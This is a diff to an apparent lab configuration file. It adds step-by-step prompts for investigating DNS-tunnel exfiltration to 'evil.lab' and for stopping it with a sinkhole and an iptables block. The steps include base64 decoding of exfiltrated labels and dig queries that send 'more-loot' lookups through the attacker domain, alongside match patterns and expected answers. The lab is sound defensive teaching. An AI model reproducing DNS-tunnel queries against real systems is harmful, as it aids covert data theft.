@@ -52,6 +52,7 @@ target_connections:
     to: dns
     kind: command
     label: "Read some lines"
+    ask: "On the DNS server, read the last 6 lines of `/var/log/queries.log`."
     command: "tail -n 6 /var/log/queries.log"
     match: '(tail|head|cat|less)\b.*queries\.log'
     expect: 'evil\.lab'
@@ -60,6 +61,7 @@ target_connections:
     to: dns
     kind: command
     label: "Count the questions by machine"
+    ask: "Column 8 is the machine that asked. Count the questions of each, the most frequent first."
     command: "awk '{print $8}' /var/log/queries.log | sort | uniq -c | sort -rn"
     match: 'queries\.log.*uniq\s+-c'
     expect: '10\.10\.0\.66'
@@ -68,6 +70,7 @@ target_connections:
     to: dns
     kind: command
     label: "See what it asks for"
+    ask: "One machine asks far too much: 10.10.0.66. Which names does it want (column 6)?"
     command: "grep 10.10.0.66 /var/log/queries.log | awk '{print $6}'"
     match: '10\.10\.0\.66.*queries\.log|queries\.log.*10\.10\.0\.66'
     expect: 'Y3VzdG9tZXIgbGlz'
@@ -76,6 +79,7 @@ target_connections:
     to: dns
     kind: command
     label: "Put the pieces together"
+    ask: "Take only the names with `evil`, cut off everything after the first dot, and turn what's left back with `base64 -d`."
     command: "grep evil /var/log/queries.log | awk '{print $6}' | cut -d. -f1 | base64 -d"
     match: 'queries\.log.*base64\s+(-d|--decode)'
     expect: 'customer list'
@@ -84,6 +88,7 @@ target_connections:
     to: dns
     kind: command
     label: "Prove that the way is open"
+    ask: "You're on that machine, pc-06. Ask for `more-loot.t.evil.lab`, and then for `t.evil.lab`, short answers."
     command: "dig +short more-loot.t.evil.lab; dig +short t.evil.lab"
     match: '^dig\b.*evil\.lab'
     expect: '10\.10\.0\.99'
@@ -92,6 +97,7 @@ target_connections:
     to: dns
     kind: command
     label: "Dig a hole for it"
+    ask: "In `/etc/dnsmasq.conf`, delete all lines with `evil.lab`, add `address=/evil.lab/0.0.0.0`, and restart `dnsmasq`."
     command: "sudo sed -i '/evil.lab/d' /etc/dnsmasq.conf; echo 'address=/evil.lab/0.0.0.0' | sudo tee -a /etc/dnsmasq.conf; sudo systemctl restart dnsmasq"
     match: 'systemctl\s+re(start|load)\s+dnsmasq'
     about: "Your DNS now answers everything under evil.lab by itself, with an address that leads nowhere. The questions never leave the house. This is called a *sinkhole*."
@@ -99,6 +105,7 @@ target_connections:
     to: dns
     kind: command
     label: "Try to smuggle again"
+    ask: "From pc-06, ask for `more-loot.t.evil.lab` again."
     command: "dig +short more-loot.t.evil.lab"
     match: '^dig\b.*evil\.lab'
     expect: '0\.0\.0\.0'
@@ -107,6 +114,7 @@ target_connections:
     to: dns
     kind: command
     label: "Close the side door"
+    ask: "On the DNS server, drop everything from 10.10.0.66, until somebody has looked at that computer."
     command: "sudo iptables -A INPUT -s 10.10.0.66 -j DROP"
     match: 'iptables\b.*INPUT.*10\.10\.0\.66.*(DROP|REJECT)'
     about: "And cut off the computer itself, until somebody has looked at it. Something is running there that shouldn't."
